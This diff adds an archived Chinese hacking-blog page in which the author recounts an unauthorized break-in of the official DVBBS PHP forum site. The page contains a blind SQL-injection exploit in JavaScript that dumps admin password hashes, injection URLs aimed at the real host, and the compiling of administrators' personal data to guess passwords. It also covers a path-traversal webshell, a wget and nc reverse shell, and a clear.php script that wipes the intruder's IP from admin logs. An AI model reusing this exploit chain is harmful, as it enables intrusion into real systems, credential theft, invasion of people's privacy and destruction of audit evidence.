@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>拿下DVBBS php官网</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>拿下DVBBS php官网</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2008-08-30 00:11:32
+
+<br>
+
+浏览：3641
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">拿下DVBBS php官网</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2008-08-30 00:11:32</span>
+<span class="meta_comments"><a href="articles-1282.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3641</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">文章作者：oldjun[S.U.S]<br>
+信息来源：oldjun's blog（<a href="https://www.t00ls.com/" target="_blank">www.oldjun.com/blog</a>）<br>
+<br>
+注意:文章已经发表在2008第7期《黑客防线》上,转载请注明出处。（最近拿站比较多，没来得及写日志，拿这篇文章凑数！）<br>
+<br>
+几个月前，DVBBS php2.0暴了一个可以直接读出管理员密码的sql注入漏洞，当时这个漏洞出来的时候，我看的心痒，怎么还会有这么弱智的漏洞，DVBBS php2.0这套代码我还没仔细看过，于是5月中旬我down下来粗略看了下，接着我花了三天的时间，拿下p.dvbbs.net，即动网php的官方网站，并得到了webshell。总的来说，这次入侵凭的是二分技术加一分运气。<br>
+<br>
+<strong>一、&nbsp; &nbsp; &nbsp; &nbsp; SQL注入漏洞：</strong><br>
+晚上检查了好久，终于在topicother.php中发现了一处sql注入漏洞，但是并不像前段时间暴的漏洞那么简单，因为不能把密码直接读出数据库并显示出来，这是个活动帖子的报名主函数，我简单搜索了下，1.0好像后来就增加了这个功能。好了，来看具体函数：<div id="code0"><pre><code class="php">function PostActive_Main(){<br>
+……<br>
+$TopicID = $GLOBALS['id'];<br>
+$activeid = trim($_GET['activeid']);//activeid并没有过滤<br>
+$timemode = $_POST['payment'];<br>
+$systemmode = trim($_POST['contact']);<br>
+$message = trim($_POST['message']);<br>
+<br>
+$gettimemode = trim($_POST['timemode']);<br>
+$getstarttime = trim($_POST['starttime']);<br>
+$getendtime = trim($_POST['endtime']);<br>
+$getexpiretime = trim($_POST['expiretime']);<br>
+<br>
+if($timemode ==0)<br>
+$costnum = 0;<br>
+else<br>
+$costnum = intval(trim($_POST['payvalue']));<br>
+//直接带进来使用了<br>
+if( $query = $db-&gt;query("SELECT u1.sex,u1.strength,u2.usersex FROM {$dv}active as u1,{$dv}user as u2 WHERE activeid={$activeid}")){<br>
+$activeinfo =&amp; $db-&gt;fetch_array($query);<br>
+if( !empty($activeinfo) ) {<br>
+$db-&gt;free_result($query);<br>
+}<br>
+}<br>
+if( $num = $db-&gt;query("SELECT count(*) as num from {$dv}activeuser where activeid='".$activeid."'")){<br>
+$activenum = $db-&gt;fetch_array($num);<br>
+if( !empty($activenum) ) {<br>
+$db-&gt;free_result($num);<br>
+}<br>
+}<br>
+…<br>
+//如果查取的activeid不正确或者后面注入的条件不成立，则显示显示str1：对不起!本活动报名人数已满!<br>
+if($activenum['num']&gt;=$activeinfo['strength']){<br>
+head(0,0,0,$arrNavMenu);<br>
+showmsg($lang['Active_Error.str1']);<br>
+exit;<br>
+}<br>
+//如果activeid正确（后面注入的条件也成立），但没有登陆，就显示str2：请登陆后操作!<br>
+if ($userid==0) {<br>
+head(0,0,0,$arrNavMenu);<br>
+showmsg($lang['Active_Error.str2']);<br>
+exit;<br>
+}<br>
+…<br>
+//如果activeid正确并且已经登陆了，递交的时候没有递交联系方式，则会显示str6这个错误：对不起联系方式不能为空或小于8个字符!<br>
+if (''==$systemmode||strlen($systemmode)&lt;8) {<br>
+head(0,0,0,$arrNavMenu);<br>
+showmsg($lang['Active_Error.str6']);<br>
+exit;<br>
+}<br>
+…<br>
+}</code></pre></div>首先先确定有没有activeid为1的活动帖子，就是在论坛目录后加上<br>
+<br>
+topicother.php?t=9&amp;action=join&amp;activeid=1<br>
+<br>
+显示“对不起!本活动报名人数已满!”则有可能不存在，自己注册个号进去发个活动帖子先。<br>
+<br>
+根据上面解释，大家是否已经看出来该怎么注入啦，并不是什么都需要工具的，想当年ACCESS手工注入又不是没注入过，判断条件正确就返回正常，错误就不正常显示；这里不也是同样的道理么，不管有没登陆，出错都显示：“对不起!本活动报名人数已满!”，如果判断条件正确，没有登陆的话显示：“请登陆后操作!”，已经登陆了显示：“对不起联系方式不能为空或小于8个字符!”于是当晚我手动测试了一下官方，并成功获得了一个管理员的16位MD5的密码。兴奋的去睡觉，躺在床上却怎么也睡不着：怎么去更简单的利用呢？一边思考，一边入睡，睡着的时候天都亮了。<br>
+<br>
+5个小时后，睡醒了继续搞，因为没有开发那种application程序的经验，所以我没想去写个exp工具，但一直手工多麻烦啊，记得以前开发网站的时候用ajax去get或者post数据并回显的，这里是不是也一样可以？于是自己尝试写，轻轻松松写出个单一判断md5某一位的ajax代码，可是在写循环的时候却出错了，后来flyh4t上线丢给我一段代码，我参考了一下然后一个可以读任意DVBBS php站点管理员密码的基于页面的Exploit code搞定了（列出主要代码）：<div id="code1"><pre><code class="javascript">function sendCall(i,j,url,w,p) {<br>
+if (p=="temp"){p=url}<br>
+//后台密码、用户名、关联的前台用户名<br>
+switch(parseInt(w)){<br>
+case 0:url = p+"/**/and/**/ascii(mid(password,"+i+",1))="+j+")/**/";break;<br>
+case 1:url = p+"/**/and/**/ascii(mid(username,"+i+",1))="+j+")/**/";break;<br>
+case 2:url = p+"/**/and/**/ascii(mid(adduser,"+i+",1))="+j+")/**/";break;<br>
+//前台密码、用户名<br>
+case 3:url = p+"/**/and/**/ascii(mid(userpassword,"+i+",1))="+j+")/**/";break;<br>
+case 4:url = p+"/**/and/**/ascii(mid(username,"+i+",1))="+j+")/**/";break;<br>
+}<br>
+if (window.ActiveXObject) {<br>
+xmlHttp = new ActiveXObject("Microsoft.XMLHTTP");<br>
+} else if (window.XMLHttpRequest) {<br>
+xmlHttp = new XMLHttpRequest();<br>
+//解决FF中跨域问题<br>
+try{<br>
+netscape.security.PrivilegeManager.enablePrivilege( "UniversalBrowserRead ");<br>
+}&nbsp; &nbsp;catch&nbsp; &nbsp;(e)&nbsp; &nbsp;{<br>
+alert( "Permission&nbsp; &nbsp;UniversalBrowserRead&nbsp; &nbsp;denied. ");<br>
+}<br>
+}<br>
+xmlHttp.onreadystatechange = function() {<br>
+if(xmlHttp.readyState == 4 &amp;&amp; xmlHttp.status ==200) {<br>
+var str = xmlHttp.responseText;<br>
+var md5hash=document.getElementById("md5hash");<br>
+if(!str.match(/\u672c\u6d3b\u52a8\u62a5\u540d\u4eba\u6570\u5df2\u6ee1/)) {<br>
+pass += String.fromCharCode(j);<br>
+md5hash.innerHTML = pass;<br>
+j = 48;<br>
+i++;<br>
+}<br>
+else {<br>
+if(j == 59&amp;&amp;(parseInt(w)==0||parseInt(w)==3)) { j = 96; }<br>
+else { j++; }<br>
+}<br>
+<br>
+if(pass.length &gt;= 16) { alert("Exploitation Successfull!. Admin MD5 Hash(or username): "+pass); return true; }<br>
+sendCall(i,j,url,w,p);<br>
+}<br>
+}<br>
+xmlHttp.open('GET', url, true);<br>
+xmlHttp.send(null);<br>
+}</code></pre></div>工具不支持中文用户名，但支持字母+数字+常用符号组合。<br>
+<br>
+接着就简单啦，先判断下官网后台的管理员人数：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fp.dvbbs.net%2Ftopicother.php%3Ft%3D9%26amp%3Baction%3Djoin%26amp%3Bactiveid%3D1%2F" target="_blank">http://p.dvbbs.net/topicother.php?t=9&amp;action=join&amp;activeid=1/</a>**/and/**/10=(select/**/count(*)/**/from/**/dv_admin)<br>
+<br>
+然后判断一下后台管理员id是从多少到多少：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fp.dvbbs.net%2Ftopicother.php%3F%2Ftopicother.php%3Ft%3D9%26amp%3Baction%3Djoin%26amp%3Bboardid%3D2%26amp%3Bid%3D1%26amp%3Bactiveid%3D1%2F" target="_blank">http://p.dvbbs.net/topicother.php?/topicother.php?t=9&amp;action=join&amp;boardid=2&amp;id=1&amp;activeid=1/</a>**/and/**/1=(select/**/count(*)/**/from/**/dv_admin/**/where/**/id=1)<br>
+<br>
+然后可以根据存在的后台id用工具去暴密码啦，速度还蛮快的，一会我就成功获得了后台所有的md5 password，cmd5.com去跑了下，只能跑出一个，其他不是not found就是要收费。到前台转了下，发现前台可以看到的管理员只有几个，貌似有的后台管理员前台并不显示为管理员，不过我也用工具暴出前台管理员的密码，留着备用，查了下，也只成功跑出了一个。<br>
+<br>
+由于动网的前台与后台管理员之间有对应关系，因此不能用这个管理的前台密码加上那个管理员的后台密码去登陆后台，研究了下代码跟数据库，后台表中的adduser这个字段就是相对应的前台密码。可是既然这样，我得到的信息就无法利用，那怎么去获得一个后台权限呢，md5的存在让注入的光华变的暗淡了，怪不得当初那个漏洞那么简单的可以读密码那些大牛们都没把官方站点拿下，官方站不存在白痴管理员啊…<br>
+<br>
+又到下午了，还是没有进展，我在想是放弃还是该怎么继续，去126邮箱翻翻ph4nt0m的一些帖子，我突然想到个方法…<br>
+<br>
+<strong>二、&nbsp; &nbsp; &nbsp; &nbsp; 社会工程学：</strong><br>
+<br>
+其实这是让我洋洋得意的地方，我自我感觉无论什么技术，都没社会工程学来的让人心动，而且只要用用心，社会工程学就可以被演绎的淋漓尽致。但是这段让我非常兴奋的经历，我还是不能多写，因为这涉及到官方多位管理员的隐私，我只是简单的入侵检测，并不想成为别有用心之人的参考。<br>
+<br>
+简单了说一下：由于adduser是中文的话，我的工具暴不了，但我可以用语句猜测（把adduser十六进制处理下就OK了）：<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fp.dvbbs.net%2Ftopicother.php%3Ft%3D9%26amp%3Baction%3Djoin%26amp%3Bactiveid%3D1%2F" target="_blank">http://p.dvbbs.net/topicother.php?t=9&amp;action=join&amp;activeid=1/</a>**/and/**/1=(select/**/count(*)/**/from/**/dv_admin/**/where/**/adduser=0x............/**/and/**/id=..)<br>
+<br>
+我用..代替省略掉十六进制用户名，后面的ID也省略下。这样，我可以轻松的猜出后台某个ID对应的前台用户名，于是我找了几个管理员作为突破口。<br>
+<br>
+因为我有前台管理员权限，于是我从前台找了下所有管理员、超级版主以及可以看到的动网团队的人员的信息，并收集归拢到一个txt文件中，然后我去百度跟谷歌搜索这些管理员的用户名，搜集一些他们平时访问的站点以及留下的信息：生日、身份证号码、QQ号码、电话号码、邮箱等等等，最后根据这些信息根据得到的md5密码猜测可能存在的密码，终于比昏昏然茫茫然的开始好多了，实在不行的时候，我再跑到DVBBS的ASP论坛去获取相关的信息，终于到最后一个下午的努力没有白费，我在晚上拿下了DVBBS php官方网站的后台：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/17051115523b9824d5c6b40735.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/17051115523b9824d5c6b40735.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+异常兴奋，我给flyh4t截了个图宣扬了下战果，然后跑到ph4nt0m发了个帖子告诉大家社会工程学的伟大（结果被众大牛牛们鄙视了…寒）<br>
+<br>
+<strong>三、&nbsp; &nbsp; &nbsp; &nbsp; 后台跨目录写文件漏洞：</strong><br>
+<br>
+一天的时间，我得到后台的管理权限，真的很艰难，但革命尚未结束，还没拿到webshell呢，不过一般而言，得到了后台权限，就离webshell不远了，flyh4t说写个模板就可以搞定了，我没着急搞，先去吃个饭…<br>
+<br>
+回来后，我在后台用syinfo.php?act=phpinfo看了下系统，典型的LAMP<br>
+（linux,apache,mysql,php）组合，看来要努力的还很多啊；我按照常规思路准备写个php的模板，可是新建模板的时候却出错了：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/17051115526959964703fdb84b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/17051115526959964703fdb84b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+不是0777权限，写不进去。怎么办？<br>
+<br>
+后台晃悠，看看可不可以找到另外的突破口，可是很不幸，从晚上翻到凌晨都没发现有一处可以利用的地方，可能php后台拿webshell的方法我不熟，一直搞惯了asp的站，到php就思路堵塞了，百度了下方法，也没找到。难道伟大的革命要结束啦？<br>
+<br>
+翻了一会，我居然在模板页面下面看到一个建目录的地方，不过依旧没权限建，哎，linux就是麻烦，如果是windows肯定不会权限这么变态的，自己的站一般情况下肯定可以写的，想到可写，我突然眼前一亮，对啊，这个站可以有可写的地方啊，比如上传头像上传图片或者文件，都需要可写的目录啊，linux权限设置的虽然变态，但总会留下个可以的地方的，可是问题是我该怎么利用？<br>
+<br>
+胡乱尝试了好多次跨目录建目录或者文件失败后（现在回想回想怎么会出错的，我把目录跟英文名搞混淆了），我决定不要盲目搞了，读读源代码，于是我打开admin里的template.php开始读，这不读不要紧，一读居然发现了可以跨目录写文件的漏洞。<br>
+<br>
+胡乱填路径肯定出错，还有出错的原因是中文名一定要输中文名，英文名称无所谓，看代码先：<div id="code2"><pre><code class="php">if(!is_dir($destfile)) {<br>
+if ($issafemode = ini_get('safe_mode')) {<br>
+show_msg($lang['page_title'], str_replace('{$TPL_DIR}', $destfile, $lang['tpl.error12']));<br>
+footer();<br>
+exit;<br>
+}<br>
+if (!mkdir($destfile, 0777)) {<br>
+show_msg($lang['page_title'], $lang['tpl.error4']);<br>
+footer();<br>
+exit;<br>
+}<br>
+}<br>
+看来$destfile是关键了，再看看这个变量是什么：<br>
+$destfile = simpleMapPath($_POST['add_directory'].'/'.$_POST['add_ename']);<br>
+有个simpleMapPath在过滤啊，怪不得，再看看这个函数：<br>
+function simpleMapPath($path)<br>
+{<br>
+global $_SERVER;<br>
+if (empty($path)) {<br>
+return false;<br>
+}<br>
+$path = preg_replace('#(?:\\+)|(?:/+)#i', '/', $path);<br>
+if ($path{0} === '/') {<br>
+$documentroot = realpath(str_replace('\\', '/', $_SERVER['DOCUMENT_ROOT']));<br>
+return $documentroot.$path;<br>
+} elseif(substr($path, 0, 3) === '../') {<br>
+return $path;<br>
+} else {<br>
+return ROOT_PATH.$path;<br>
+}<br>
+}</code></pre></div>这段函数看的我有点无语，实在看不出来他想过滤什么…专门写了个php文件把这个函数复制进去本机测试了下，完全可以写进上一层的目录。<br>
+<br>
+无论是绝对路径还是相对路径都可以轻松在uploadfile里写个目录，然后写个模板里面，编辑下，于是拿到了webshell。此时天都快亮了，想睡觉的，可是睡不着，何不一气呵成，拿下系统权限？<br>
+<br>
+<strong>四、&nbsp; &nbsp; &nbsp; &nbsp; 失败的提权：</strong><br>
+<br>
+由于提权失败了，所以这部分我也简单略过，虽然这花费了我一半的时间，可是水平不济啊。管理员权限给的太变态了，除了uploadfile，其他所有目录都不可写…不管了，有可写的地方就可以了，先查下服务器版本，输入uname -a;id，返回：<br>
+Linux p.dvbbs.net 2.6.9-5.ELsmp #1 SMP Wed Jan 5 19:30:39 EST 2005 i686 i686 i386 GNU/Linux<br>
+uid=2(daemon) gid=2(daemon) groups=1(bin),2(daemon),4(adm),7(lp)<br>
+检查了下perl 、wget，都安装上了，于是wget一个comeback.pl，接着用NC反弹下，也成功反弹回来本地shell，心想这么顺利啊，接下来就是提权了，可是翻遍了milw0rm.com，找了各种提权的利用程序，就是没有一个能成功的，我百度谷歌了N久，网上有关linux下提权的文章非常少，有的基本都是一个样，反弹一下然后提权，可是大家能轻松提权的prtcl.c在这里对它无可奈何…<br>
+<br>
+到了下午实在太困了睡了一会儿，醒来后继续搞，但最后还是以失败告终，并且把它服务器溢出挂了，我赶紧收手，哎，我太菜了，就不做坏事了，留个页面纪念下：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1705/17051115527c93966d0c20e53e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1705/17051115527c93966d0c20e53e.jpg" class="size-full visible animated" width="442px"></a></div><br>
+<br>
+<strong>五、&nbsp; &nbsp; &nbsp; &nbsp; 清理残留：</strong><br>
+<br>
+Linux下的残留我就没办法了，没提权成功，权限太小；但网站留下来的东西必须清理掉。于是写个clear.php：<div id="code3"><pre><code class="php">&lt;?php<br>
+define('ISDVBBS', TRUE);<br>
+require '../inc/config.php';<br>
+require '../inc/dv_clssql.php';<br>
+$db= new sqldb();<br>
+defined('DV_MUF_DB_HOST') AND ($dbhost = DV_MUF_DB_HOST);<br>
+$db-&gt;connect($dbhost, $dbuser, $dbpw, $dbname , $charset,$pconnect);<br>
+//清除我新建的模板<br>
+$db-&gt;query("DELETE FROM dv_styles WHERE name='啊啊啊'");<br>
+//清除我所在的IP后台操作日志<br>
+$db-&gt;query("DELETE FROM dv_log WHERE l_ip='58.213.51.65'");<br>
+echo "ok!";<br>
+?&gt;</code></pre></div>传到uploadfile里面，浏览器里运行下，于是ok…<br>
+<br>
+总结：到此为止，入侵告一段落，由于水平有限，所以耗时比较多，整整三天睡了十个多小时（绝大多数时间耗在失败的提权里），这里我只想说，没有绝对安全的程序，也没有绝对安全的网站，技术固然重要，思路也必不可少。最后感谢flyh4t给予的大力支持，感谢老婆rolin的鼓励与端茶送水:)，欢迎大家访问我的网站：<a href="https://www.t00ls.com/" target="_blank">http://www.oldjun.com</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
